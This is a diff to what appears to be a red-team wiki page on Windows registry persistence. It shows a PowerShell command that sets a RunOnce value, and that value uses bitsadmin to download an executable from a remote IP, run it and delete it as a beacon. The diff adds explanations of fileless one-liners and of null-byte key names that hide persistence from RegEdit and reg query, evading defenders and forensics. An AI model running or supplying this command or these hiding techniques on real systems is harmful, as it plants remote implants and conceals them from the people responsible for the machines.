@@ -31,14 +31,19 @@ Example: Adding a bitsadmin one-liner to execute a beacon
 New-ItemProperty -Path "HKCU:\SOFTWARE\Microsoft\Windows\CurrentVersion\RunOnce" -Name "Beacon" -Value "cmd.exe /c bitsadmin /transfer 9bc7 http://172.16.179.136:80/acc %APPDATA%\9bc7.exe&%APPDATA%\9bc7.exe&del %APPDATA%\9bc7.exe"
 ```
 
-**Using the GUI:**
-
 ### Adding Stealth ###
 
 **Fileless One-Liners**
 
+Using fileless techniques reduces the chances that a defender will detect the persistence by running across the file on the filesystem and can make forensics more difficult.
+
+Some examples are mentioned here but the listing here will not be maintained. A list of commands to gain code execution can be found on the code execution page of this wiki.
+
+
+
 **Null Byte Key Names**
 
+This technique involves setting the first character of the key name to a null (0x00) byte, causing standard tools such as RegEdit.exe and RegEdt32.exe to be unable to read the key name or value, though an error message will be presented to the user. Command line or script utilities such as `reg query` and `Get-ItemProperty` do not detect the key at all or display an error message. Other tools such as Sysinternals Autoruns can read the value of the key but does not have the capabilities or removing the key.
 
 ## Service DLLs/Exes ##
 
